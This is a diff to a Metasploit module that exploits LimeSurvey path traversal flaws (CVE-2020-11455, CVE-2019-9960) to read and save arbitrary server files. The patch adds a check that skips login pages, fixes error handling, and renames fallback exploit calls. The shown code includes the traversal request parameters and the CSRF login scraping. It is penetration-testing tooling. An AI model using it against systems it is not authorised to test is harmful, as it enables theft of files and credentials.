@@ -79,7 +79,7 @@ class MetasploitModule < Msf::Auxiliary
         'path' => "#{traversal}#{datastore['FILE']}"
       }
     })
-    if res && res.code == 200 && !res.body.empty?
+    if res && res.code == 200 && !res.body.empty? && !login_page?(res)
       loot = store_loot('', 'text/plain', ip, res.body, datastore['FILE'], 'LimeSurvey Path Traversal')
       print_good("File stored to: #{loot}")
     else
@@ -98,7 +98,7 @@ class MetasploitModule < Msf::Auxiliary
         'sZip' => "#{traversal}#{datastore['FILE']}"
       }
     })
-    if res && res.code == 200 && !res.body.empty?
+    if res && res.code == 200 && !res.body.empty? && !login_page?(res)
       loot = store_loot('', 'text/plain', ip, res.body, datastore['FILE'], 'LimeSurvey Path Traversal')
       print_good("File stored to: #{loot}")
     else
@@ -120,12 +120,18 @@ class MetasploitModule < Msf::Auxiliary
         'r' => 'admin/export/sa/downloadZip'
       }
     })
-    if res && res.code == 200 && !res.body.empty?
+    if res && res.code == 200 && !res.body.empty? && !login_page?(res)
       loot = store_loot('', 'text/plain', ip, res.body, datastore['FILE'], 'LimeSurvey Path Traversal')
       print_good("File stored to: #{loot}")
     else
       print_bad('File not found or server not vulnerable')
     end
+  end
+
+  # An expired session returns the login page with HTTP 200. Storing that as
+  # loot would report a login form as the retrieved file.
+  def login_page?(res)
+    res.body.include?('csrfTokenName') || res.body.include?('authentication/sa/login')
   end
 
   def login
@@ -134,8 +140,11 @@ class MetasploitModule < Msf::Auxiliary
       'method' => 'GET',
       'uri' => normalize_uri(uri, 'index.php', 'admin', 'authentication', 'sa', 'login')
     })
+    unless res
+      print_error('No response from server')
+      fail_with(Failure::NoAccess, 'No response from server')
+    end
     cookie = res.get_cookies
-    fail_with(Failure::NoAccess, 'No response from server') unless res
 
     # this regex is version 4+ compliant, will fail on earlier versions which aren't vulnerable anyways.
     /"csrfTokenName":"(?<csrf_name>\w+)"/i =~ res.body
@@ -187,8 +196,9 @@ class MetasploitModule < Msf::Auxiliary
       # try them all!!!
       print_status('Unable to determine version, trying all exploits')
       cve_2020_11455 cookie, ip
-      cve_2019_9960_3_15_9 cookie, ip
-      cve_2019_9960_pre3_15_9 cookie, ip
+      cve_2019_9960_version_3 cookie, ip
+      cve_2019_9960_pre25 cookie, ip
+      return
     end
     vprint_status "Version Detected: #{version.version}"
     if version.between?(Rex::Version.new('4.0'), Rex::Version.new('4.1.11'))
